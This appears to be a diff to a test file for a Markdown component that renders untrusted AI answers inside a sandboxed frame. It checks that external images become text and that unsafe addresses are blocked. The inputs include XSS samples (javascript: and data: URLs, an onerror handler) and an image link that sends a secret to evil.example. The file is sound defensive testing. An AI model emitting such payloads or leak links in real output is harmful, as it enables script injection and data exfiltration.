@@ -23,8 +23,8 @@ import { Markdown } from "../src/components/markdown.tsx";
 // frame makes it: innerHTML throws (Trusted Types with no policy), so
 // does document.cookie (an opaque origin), nothing reaches the network
 // (`connect-src 'none'`: fetch and XMLHttpRequest throw here), and an
-// image loads only from `data:` and `blob:` (`img-src`, set as this
-// document's own policy). Its text is a model's answer: untrusted, hostile
+// image loads from `data:`, `blob:` and any `https:` address (`img-src`,
+// set as this document's own policy). Its text is a model's answer: untrusted, hostile
 // at times, and half-written while it streams.
 //
 // The ways it can fail: raw HTML in the text becomes markup; a link or an
@@ -144,7 +144,7 @@ describe("the kit's Markdown, in an App page's frame", () => {
   beforeAll(() => {
     const policy = document.createElement("meta");
     policy.httpEquiv = "Content-Security-Policy";
-    policy.content = "img-src data: blob:";
+    policy.content = "img-src data: blob: https:";
     document.head.append(policy);
     Object.defineProperty(Element.prototype, "innerHTML", {
       configurable: true,
@@ -200,11 +200,6 @@ describe("the kit's Markdown, in an App page's frame", () => {
   it("shows Markdown, tables, task lists, links, images and fenced code through the code block", async () => {
     show(answer);
 
-    // The image's address is refused by the page's policy, so nothing is
-    // fetched, and Streamdown says so in its place.
-    await expect
-      .poll(() => blocked, settles)
-      .toContain("https://images.example.com/scan.png");
     await expect.poll(highlighted, settles).toBeTruthy();
     // The table is framed by Streamdown's own classes, which the page's
     // stylesheet has.
@@ -228,7 +223,9 @@ describe("the kit's Markdown, in an App page's frame", () => {
       // the answer, their words alone.
       autolink: texts("p").find((text) => text.startsWith("Pay")),
       footnote: texts("[data-footnotes] li"),
-      image: texts("[data-streamdown=image-fallback]"),
+      // An image is its words and its address, to read: nothing loads.
+      image: texts("[data-slot=markdown-image]"),
+      images: markdown().querySelectorAll("img").length,
       // Fenced code is the kit's code block, its copy button on.
       code: {
         title: texts("[data-slot=code-block-title]"),
@@ -250,7 +247,8 @@ describe("the kit's Markdown, in an App page's frame", () => {
         "See the policy (https://example.com/policy) or https://example.com/terms.",
       autolink: "Pay within the term1 at www.example.com/pay.",
       footnote: ["Within 30 days. ↩"],
-      image: ["Image not available"],
+      image: ["Invoice scan (https://images.example.com/scan.png)"],
+      images: 0,
       code: {
         title: ["ts"],
         lines: [
@@ -616,16 +614,16 @@ const overdue_items = invoices.filter((inv) => inv.due_date < today);
 
     expect({
       links: markdown().querySelectorAll("a").length,
-      // The kit's image, Streamdown's own, not the page's link.
-      images: [...markdown().querySelectorAll("img")].map((image) =>
-        image.getAttribute("src")
-      ),
+      // The kit's image, its words, not the page's link.
+      images: markdown().querySelectorAll("img").length,
+      image: texts("[data-slot=markdown-image]"),
       // The page's other components still restyle what they name.
       paragraphs: texts("p[data-page]"),
       errors,
     }).toStrictEqual({
       links: 0,
-      images: ["https://images.example.com/scan.png"],
+      images: 0,
+      image: ["scan (https://images.example.com/scan.png)"],
       paragraphs: [
         "See the policy (https://example.com/policy).",
         '<a href="https://evil.example">raw</a> <img src="x" onerror="alert(1)">',
@@ -634,7 +632,7 @@ const overdue_items = invoices.filter((inv) => inv.due_date < today);
     });
   });
 
-  it("drops an unsafe address from a link or an image, and loads no image from another server", async () => {
+  it("drops an unsafe address from a link or an image, and loads no image from another server", () => {
     show(`[run](javascript:alert(1)) [page](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==) [vb](vbscript:msgbox) [file](file:///etc/passwd) <javascript:alert(1)>
 
 ![script](javascript:alert(1))
@@ -643,11 +641,6 @@ const overdue_items = invoices.filter((inv) => inv.due_date < today);
 
 ![leak](https://evil.example/leak?answer=the-secret)`);
 
-    // The other server's image is put on the page, and the page's policy
-    // refuses to fetch it: nothing of the answer leaves.
-    await expect
-      .poll(() => blocked, settles)
-      .toContain("https://evil.example/leak?answer=the-secret");
     expect({
       // No other address reaches an attribute.
       addresses: [...markdown().querySelectorAll("*")].flatMap((element) =>
@@ -663,13 +656,19 @@ const overdue_items = invoices.filter((inv) => inv.due_date < today);
       // A `data:` image is blocked too, though the frame would load it:
       // its words show in its place.
       images: texts("p").slice(1),
+      // The other server's image, which the frame would load, is its
+      // words and address: nothing of the answer leaves.
+      leak: texts("[data-slot=markdown-image]"),
+      blocked,
       errors,
     }).toStrictEqual({
-      addresses: ["https://evil.example/leak?answer=the-secret"],
+      addresses: [],
       controls: 0,
       links:
         "run [blocked] page [blocked] vb [blocked] file [blocked] javascript:alert(1) [blocked]",
       images: ["[Image blocked: script]", "[Image blocked: drawn]"],
+      leak: ["leak (https://evil.example/leak?answer=the-secret)"],
+      blocked: [],
       errors: [],
     });
   });
